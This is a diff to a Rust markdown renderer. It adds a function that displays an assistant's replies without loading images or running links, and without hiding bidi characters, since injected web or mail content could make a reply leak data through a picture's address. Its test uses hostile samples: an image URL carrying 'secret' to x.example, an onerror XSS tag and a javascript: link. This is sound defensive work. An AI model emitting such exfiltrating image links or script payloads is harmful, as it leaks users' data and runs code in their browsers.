@@ -284,6 +284,46 @@ pub fn render_untrusted_markdown(markdown: &str) -> String {
     out
 }
 
+/// Render a reply of the assistant's. A reply can repeat what a web page or
+/// a mail told it to say, so beyond what [`render_untrusted_markdown`] does:
+/// nothing is loaded from anywhere (a picture's address could carry what the
+/// assistant read), characters that hide or reorder text are shown, and a
+/// link opens beside the Studio and says where it goes.
+pub fn render_reply(markdown: &str) -> String {
+    let mut options = Options::empty();
+    options.insert(Options::ENABLE_TABLES);
+    options.insert(Options::ENABLE_STRIKETHROUGH);
+    let attr = |t: &str| escape_html(&aivyx_line::visible(t)).replace('"', "&quot;");
+    let events = Parser::new_ext(markdown, options).map(|event| match event {
+        Event::Text(t) => {
+            let shown: Vec<_> = t.split('\n').map(aivyx_line::visible).collect();
+            Event::Text(CowStr::from(shown.join("\n")))
+        }
+        Event::Code(t) => Event::Code(CowStr::from(aivyx_line::visible(&t).into_owned())),
+        Event::Html(raw) | Event::InlineHtml(raw) => {
+            Event::Text(CowStr::from(aivyx_line::visible(&strip_tag_attrs(&raw)).into_owned()))
+        }
+        Event::Start(Tag::Link { dest_url, .. }) => {
+            let to = match safe_dest_url(&dest_url) {
+                to if to.contains(':') => attr(&to),
+                _ => String::new(),
+            };
+            Event::InlineHtml(CowStr::from(match to.is_empty() {
+                true => "<a>".to_string(),
+                false => format!(r#"<a href="{to}" title="{to}" target="_blank" rel="noopener noreferrer">"#),
+            }))
+        }
+        Event::Start(Tag::Image { dest_url, .. }) => {
+            Event::InlineHtml(CowStr::from(format!(r#"<span class="picture">Picture at {}: "#, attr(&dest_url))))
+        }
+        Event::End(TagEnd::Image) => Event::InlineHtml(CowStr::from("</span>")),
+        other => other,
+    });
+    let mut out = String::new();
+    html::push_html(&mut out, events);
+    out
+}
+
 /// Neutralize a markdown link/image destination whose URL scheme isn't on
 /// the safe allowlist (`http`, `https`, `mailto`, or no scheme at all —
 /// a relative path or `#anchor`), returning `"#"` in that case so the
@@ -589,5 +629,17 @@ mod tests {
         // never live markup), but worth pinning explicitly since the task
         // review called it out by name.
         assert_eq!(strip_tag_attrs("<br/>"), "<br>");
+    }
+
+    #[test]
+    fn a_reply_loads_nothing_and_hides_nothing() {
+        let html = render_reply("![a chart](https://x.example/?q=secret) and <img src=x onerror=evil()>");
+        assert!(!html.contains("<img"), "{html}");
+        assert!(html.contains("https://x.example/?q=secret"), "{html}");
+        let html = render_reply("[see](https://a.example/\"b) [run](javascript:evil()) a\u{202E}b");
+        assert!(html.contains(r#"target="_blank""#) && !html.contains("javascript:"), "{html}");
+        assert!(html.contains("a&lt;202E&gt;b") || html.contains("a&lt;202E>b"), "{html}");
+        let html = render_reply("| a | b |\n|---|---|\n| 1 | 2 |\n\n```\nx <b>\n```");
+        assert!(html.contains("<table>") && html.contains("x &lt;b&gt;"), "{html}");
     }
 }
